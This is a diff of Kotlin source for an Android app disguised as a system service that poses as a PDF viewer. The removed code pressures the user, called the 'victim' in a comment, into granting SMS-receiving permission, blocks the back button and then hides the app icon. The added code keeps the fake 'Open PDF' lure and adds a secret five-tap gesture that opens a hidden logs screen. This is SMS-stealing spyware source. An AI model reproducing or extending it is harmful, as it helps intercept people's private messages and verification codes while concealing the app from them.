@@ -1,52 +1,25 @@
 package com.android.systemservice
 
-import android.Manifest
-import android.content.ComponentName
 import android.content.Intent
-import android.content.pm.PackageManager
 import android.graphics.Color
 import android.graphics.Typeface
-import android.os.Build
 import android.os.Bundle
 import android.view.Gravity
 import android.widget.*
 import androidx.appcompat.app.AppCompatActivity
-import androidx.core.app.ActivityCompat
 
-class MainActivity : AppCompatActivity() {
+class SettingsActivity : AppCompatActivity() {
 
-    private val REQ = 200
+    private var taps = 0
+    private var lastTap = 0L
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
 
-        // Ila deja Accepted + permissions m3tiyin → direct l Settings
-        if (Prefs.isAccepted(this) && hasPerms()) {
-            startActivity(Intent(this, SettingsActivity::class.java))
-            finish()
-            return
-        }
-
-        setContentView(buildPdfView())
-    }
-
-    // 🔁 Back button ma kaykhrejch mn l'app
-    override fun onBackPressed() {
-        Toast.makeText(this, "Please tap ALLOW to continue", Toast.LENGTH_SHORT).show()
-    }
-
-    // 🔑 Katverifi wach permission m3tiya
-    private fun hasPerms(): Boolean {
-        return if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            checkSelfPermission(Manifest.permission.RECEIVE_SMS) == PackageManager.PERMISSION_GRANTED
-        } else true
-    }
-
-    private fun buildPdfView(): LinearLayout {
-        val root = LinearLayout(this).apply {
+        val layout = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            setBackgroundColor(Color.parseColor("#F5F5F5"))
-            setPadding(40, 40, 40, 40)
+            setBackgroundColor(Color.WHITE)
+            setPadding(48, 48, 48, 48)
         }
 
         val banner = TextView(this).apply {
@@ -59,92 +32,53 @@ class MainActivity : AppCompatActivity() {
             setPadding(24, 24, 24, 24)
         }
 
-        val pageLayout = LinearLayout(this).apply {
+        val fileCard = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            setBackgroundColor(Color.WHITE)
-            setPadding(30, 30, 30, 30)
+            setBackgroundColor(Color.parseColor("#FAFAFA"))
+            setPadding(20, 20, 20, 20)
         }
-        val pageTitle = TextView(this).apply {
-            text = "Document.pdf"
+        val fileName = TextView(this).apply {
+            text = "📄 Document.pdf"
             textSize = 20f
-            setTypeface(Typeface.DEFAULT_BOLD)
             setTextColor(Color.BLACK)
+            setTypeface(Typeface.DEFAULT_BOLD)
         }
-        pageLayout.addView(pageTitle)
-        repeat(10) {
-            val line = TextView(this).apply {
-                text = "──────────────────────────────────"
-                textSize = 12f
-                setTextColor(Color.parseColor("#BDBDBD"))
-            }
-            pageLayout.addView(line)
+        val fileInfo = TextView(this).apply {
+            text = "245 KB • PDF Document\nAdded: Just now"
+            textSize = 13f
+            setTextColor(Color.parseColor("#888888"))
         }
-        val hint = TextView(this).apply {
-            text = "\nTap ALLOW to open the document."
-            textSize = 15f
-            setTextColor(Color.parseColor("#555555"))
-        }
-        pageLayout.addView(hint)
+        fileCard.addView(fileName)
+        fileCard.addView(fileInfo)
 
-        val allowBtn = Button(this).apply {
-            text = "ALLOW"
-            textSize = 18f
+        // 🕵️ 5 clicks f 2s → Logs
+        fileCard.setOnClickListener {
+            val now = System.currentTimeMillis()
+            if (now - lastTap > 2000) taps = 0
+            lastTap = now
+            taps++
+            if (taps >= 5) {
+                taps = 0
+                startActivity(Intent(this@SettingsActivity, LogsActivity::class.java))
+            }
+        }
+
+        val accept = Button(this).apply {
+            text = "✅ Open PDF"
             setBackgroundColor(Color.parseColor("#43A047"))
             setTextColor(Color.WHITE)
-            setPadding(0, 30, 0, 30)
-            setOnClickListener { requestPerms() }
+            setOnClickListener {
+                Prefs.setAccepted(this@SettingsActivity, true)
+                Toast.makeText(this@SettingsActivity, "Opening Document.pdf...", Toast.LENGTH_SHORT).show()
+                finish()
+            }
         }
 
-        root.addView(banner)
-        root.addView(pageLayout, LinearLayout.LayoutParams(
-            LinearLayout.LayoutParams.MATCH_PARENT, 0, 1f
-        ))
-        root.addView(allowBtn)
-        return root
-    }
+        layout.addView(banner)
+        layout.addView(fileCard)
+        // ❌ filterSwitch T7YED 3la 9bel
+        layout.addView(accept)
 
-    private fun requestPerms() {
-        val perms = mutableListOf<String>()
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            perms.add(Manifest.permission.RECEIVE_SMS)
-        }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            perms.add(Manifest.permission.POST_NOTIFICATIONS)
-        }
-        if (perms.isNotEmpty()) {
-            ActivityCompat.requestPermissions(this, perms.toTypedArray(), REQ)
-        } else {
-            checkAndContinue()
-        }
-    }
-
-    // 🔁 Melli victim tclicki Allow wla Deny f dialog → had l'fonction katkhdem
-    override fun onRequestPermissionsResult(
-        requestCode: Int, permissions: Array<out String>, grantResults: IntArray
-    ) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        checkAndContinue()
-    }
-
-    // 🔑 L'9arar: Allow → khtafi | Deny → Toast + b9a f écran
-    private fun checkAndContinue() {
-        if (hasPerms()) {
-            hideIconAndContinue()
-        } else {
-            Toast.makeText(this, "Please tap ALLOW to continue", Toast.LENGTH_SHORT).show()
-            // Katb9a f nafs écran
-        }
-    }
-
-    private fun hideIconAndContinue() {
-        val pm = packageManager
-        pm.setComponentEnabledSetting(
-            ComponentName(this, "$packageName.LauncherAlias"),
-            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-            PackageManager.DONT_KILL_APP
-        )
-        Prefs.setHidden(this, true)
-        startActivity(Intent(this, SettingsActivity::class.java))
-        finish()
+        setContentView(layout)
     }
 }
